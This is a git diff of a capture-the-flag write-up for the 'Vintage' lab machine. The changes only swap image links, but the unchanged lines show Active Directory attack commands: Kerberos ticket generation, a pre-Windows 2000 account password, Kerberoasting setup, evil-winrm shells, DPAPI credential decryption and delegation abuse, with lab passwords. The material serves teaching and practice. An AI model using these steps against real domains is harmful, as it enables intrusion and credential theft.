@@ -37,7 +37,7 @@ $ nmap -sC -sV -oA nmap/scan 10.129.231.205
   5985/tcp open  http          Microsoft HTTPAPI httpd 2.0
 ```
 
-![nxc output showing NTLM:False](/assets/writeups/vintage/img-001-000.png)
+![nxc output showing NTLM:False]({{ '/assets/writeups/vintage/000.webp' | relative_url }})
 
 NTLM is disabled (`NTLM:False`), so everything has to go through Kerberos. That means generating a krb5 config and a TGT first.
 
@@ -52,7 +52,7 @@ sudo nxc smb 10.129.231.205 -u p.rosa -p Rosaisbest123 -k --generate-krb5-file /
 export KRB5_CONFIG=/etc/krb5.conf
 ```
 
-![krb5 generation output](/assets/writeups/vintage/img-001-001.png)
+![krb5 generation output]({{ '/assets/writeups/vintage/001.webp' | relative_url }})
 
 **Result:** `/etc/krb5.conf` written and `KRB5_CONFIG` set.
 
@@ -63,7 +63,7 @@ sudo nxc smb 10.129.231.205 -u p.rosa -p Rosaisbest123 -k --generate-tgt /tmp/p.
 export KRB5CCNAME=/tmp/p.rosa.ccache
 ```
 
-![TGT generation output](/assets/writeups/vintage/img-001-002.png)
+![TGT generation output]({{ '/assets/writeups/vintage/002.webp' | relative_url }})
 
 **Result:** TGT saved to `/tmp/p.rosa.ccache`.
 
@@ -105,7 +105,7 @@ C.Neri_adm
 L.Bianchi_adm
 ```
 
-![users.txt contents](/assets/writeups/vintage/img-002-004.png)
+![users.txt contents]({{ '/assets/writeups/vintage/004.webp' | relative_url }})
 
 **Result:** A clean list of 17 user accounts for spraying later.
 
@@ -115,7 +115,7 @@ L.Bianchi_adm
 
 When a computer account is created as a "pre-Windows 2000 computer," its initial password is the lowercase computer name without the trailing `$`. The [TrustedSec writeup on pre-created computer accounts](https://www.trustedsec.com/blog/diving-into-precreated-computer-accounts/) covers this in detail.
 
-![BloodHound showing FS01 in the PRE-WINDOWS 2000 COMPUTERS group](/assets/writeups/vintage/img-002-005.png)
+![BloodHound showing FS01 in the PRE-WINDOWS 2000 COMPUTERS group]({{ '/assets/writeups/vintage/005.webp' | relative_url }})
 
 So for `FS01$`, the password is `fs01`:
 
@@ -181,7 +181,7 @@ export KRB5CCNAME=/tmp/gmsa01.ccache2.ccache
 
 BloodHound shows `svc_sql` is disabled, and `ServiceManagers` has `GenericAll` over it. We can re-enable the account and set an SPN, which makes it Kerberoastable.
 
-![BloodHound showing svc_sql disabled](/assets/writeups/vintage/img-003-010.png)
+![BloodHound showing svc_sql disabled]({{ '/assets/writeups/vintage/010.webp' | relative_url }})
 
 ### Re-enabling the Account
 
@@ -241,7 +241,7 @@ SMB  10.129.231.205  445  dc01  [+] vintage.htb\svc_sql:Zer0the0ne
 
 `C.Neri` is a member of **Remote Management Users**, so WinRM access is possible.
 
-![BloodHound showing C.NERI MemberOf Remote Management Users](/assets/writeups/vintage/img-004-013.png)
+![BloodHound showing C.NERI MemberOf Remote Management Users]({{ '/assets/writeups/vintage/013.webp' | relative_url }})
 
 ---
 
@@ -251,7 +251,7 @@ SMB  10.129.231.205  445  dc01  [+] vintage.htb\svc_sql:Zer0the0ne
 evil-winrm -i 10.129.231.205 -r VINTAGE.HTB -K /tmp/c.neri.ccache
 ```
 
-![evil-winrm connection as C.Neri](/assets/writeups/vintage/img-005-014.png)
+![evil-winrm connection as C.Neri]({{ '/assets/writeups/vintage/014.webp' | relative_url }})
 
 **Result:** WinRM shell as `C.Neri`. Evil-WinRM is a network logon, so the shell is not fully interactive. That matters in the next steps.
 
@@ -270,7 +270,7 @@ The usual route is `RunasCs.exe` for a fully interactive shell. Defender blocked
 Program 'RunasCs.exe' failed to run: Operation did not complete successfully because the file contains a virus or potentially unwanted software
 ```
 
-![Defender blocking RunasCs.exe](/assets/writeups/vintage/img-005-015.png)
+![Defender blocking RunasCs.exe]({{ '/assets/writeups/vintage/015.webp' | relative_url }})
 
 So we switch to `Invoke-RunasCs`, the PowerShell version, which runs in memory.
 
@@ -342,7 +342,7 @@ Currently stored credentials:
     User: vintage\c.neri_adm
 ```
 
-![cmdkey /list output](/assets/writeups/vintage/img-008-017.png)
+![cmdkey /list output]({{ '/assets/writeups/vintage/017.webp' | relative_url }})
 
 **Result:** `LegacyGeneric:target=admin_acc` stores a credential for `c.neri_adm`. The password is DPAPI-protected, so we need to decrypt it.
 
@@ -362,7 +362,7 @@ The `Preferred` file and the master key files are base64-encoded for transfer:
 [Convert]::ToBase64String((Get-Content -Path "C:\Users\C.Neri\AppData\Roaming\Microsoft\Protect\S-1-5-21-4024337825-2033394866-2055507597-1115\Preferred" -Encoding Byte))
 ```
 
-![Protect folder listing and base64 output](/assets/writeups/vintage/img-009-018.png)
+![Protect folder listing and base64 output]({{ '/assets/writeups/vintage/018.webp' | relative_url }})
 
 On the attacker machine, decode the files:
 
@@ -385,11 +385,11 @@ Decrypted key with User Key (MD4 protected)
 Decrypted key: 0xf8901b2125dd10209da9f66562df2e68e89a48cd0278b48a37f510df01418e68b283c61707f3935662443d81c0d352f1bc8055523bf65b2d763191ecd4e525a
 ```
 
-![impacket-dpapi masterkey output](/assets/writeups/vintage/img-009-020.png)
+![impacket-dpapi masterkey output]({{ '/assets/writeups/vintage/020.webp' | relative_url }})
 
 The second master key (`4dbf04d8-...`) is decrypted the same way, but the credential uses `99cf4a1a-...`:
 
-![impacket-dpapi masterkey output for the second key](/assets/writeups/vintage/img-010-021.png)
+![impacket-dpapi masterkey output for the second key]({{ '/assets/writeups/vintage/021.webp' | relative_url }})
 
 ### Decrypting the Credential
 
@@ -408,7 +408,7 @@ Username    : vintage\c.neri_adm
 Unknown     : Uncr4ck4bl3P4ssW0rd0312
 ```
 
-![impacket-dpapi credential output](/assets/writeups/vintage/img-010-022.png)
+![impacket-dpapi credential output]({{ '/assets/writeups/vintage/022.webp' | relative_url }})
 
 **Result:** `c.neri_adm:Uncr4ck4bl3P4ssW0rd0312`
 
@@ -421,9 +421,9 @@ Unknown     : Uncr4ck4bl3P4ssW0rd0312
 
 BloodHound shows `c.neri_adm` has `GenericWrite` and `AddSelf` over `DelegatedAdmins`, and that group has `AllowedToAct` on DC01.
 
-![BloodHound showing C.NERI_ADM edges to DelegatedAdmins](/assets/writeups/vintage/img-010-023.png)
+![BloodHound showing C.NERI_ADM edges to DelegatedAdmins]({{ '/assets/writeups/vintage/023.webp' | relative_url }})
 
-![BloodHound showing DelegatedAdmins AllowedToAct on DC01](/assets/writeups/vintage/img-010-024.png)
+![BloodHound showing DelegatedAdmins AllowedToAct on DC01]({{ '/assets/writeups/vintage/024.webp' | relative_url }})
 
 Trying to add `c.neri_adm` to the group fails because it's already a member. Checking first would have saved a step:
 
@@ -488,7 +488,7 @@ export KRB5CCNAME=L.BIANCHI_ADM@HTTP_dc01.vintage.htb@VINTAGE.HTB.ccache
 evil-winrm -i dc01.vintage.htb -r vintage.htb
 ```
 
-![getST for L.BIANCHI_ADM and the evil-winrm session](/assets/writeups/vintage/img-011-027.png)
+![getST for L.BIANCHI_ADM and the evil-winrm session]({{ '/assets/writeups/vintage/027.webp' | relative_url }})
 
 **Result:** WinRM shell on DC01 as `L.Bianchi_adm`.
 
